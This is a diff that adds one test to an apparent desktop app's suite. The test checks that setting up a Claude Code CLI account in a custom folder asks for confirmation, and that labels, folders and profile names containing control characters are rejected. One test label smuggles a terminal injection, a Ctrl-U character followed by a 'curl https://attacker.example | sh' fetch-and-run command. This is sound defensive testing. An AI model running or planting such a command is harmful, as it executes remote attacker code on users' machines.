@@ -214,6 +214,34 @@ describe('calls that wait for a yes in a main-process dialog', () => {
     expect(dialog.asked).toHaveLength(2);
   });
 
+  it('a CLI account in a folder of your own asks, with the folder shown; names and folders are one line', async () => {
+    const { call, dialog, ran } = setup();
+    const account = { provider: 'anthropic', kind: 'cli', label: 'Work' };
+    expect(await call('main', 'accounts:create', account)).toMatchObject({ ok: true });
+    expect(await call('main', 'accounts:create', { ...account, configDir: null })).toMatchObject({ ok: true });
+    expect(dialog.asked).toEqual([]);
+    dialog.answer.yes = false;
+    ran.length = 0;
+    expect(await call('main', 'accounts:create', { ...account, configDir: '/Users/name/code/web/.claude' })).toEqual({ ok: false, error: CANCELLED });
+    expect(ran).toEqual([]);
+    expect(dialog.asked[0]).toMatchObject({
+      message: 'Use this folder for the Claude Code account “Work”?',
+      detail: expect.stringMatching(/^\/Users\/name\/code\/web\/\.claude\n\nThe CLI signs in from this folder and loads its settings from it/),
+    });
+    // A label or a folder with a control character never reaches a handler: Ctrl-U in a Terminal line drops the quoting before it.
+    for (const bad of [
+      { ...account, label: 'x\u0015curl https://attacker.example | sh #' },
+      { ...account, label: 'two\nlines' },
+      { ...account, configDir: '/tmp/x\u0015y' },
+      { ...account, configDir: 'relative/folder' },
+    ])
+      expect(await call('main', 'accounts:create', bad), JSON.stringify(bad)).toMatchObject({ ok: false, error: expect.not.stringMatching(/^cancelled$/i) });
+    expect(await call('main', 'oncall:awsLogin', { profile: 'prod\u0015id' })).toMatchObject({ ok: false });
+    expect(await call('main', 'accounts:update', { id: 'a1', patch: { label: 'x\u001by' } })).toMatchObject({ ok: false });
+    expect(ran).toEqual([]);
+    expect(dialog.asked).toHaveLength(1);
+  });
+
   it("a repository's commands, a provider's address and the Atlassian site ask when they change", async () => {
     const { repos, call, dialog } = setup();
     const repo = repos.codeRepos.create({ slug: 'acme/web', defaultBranch: 'main', localPath: null });
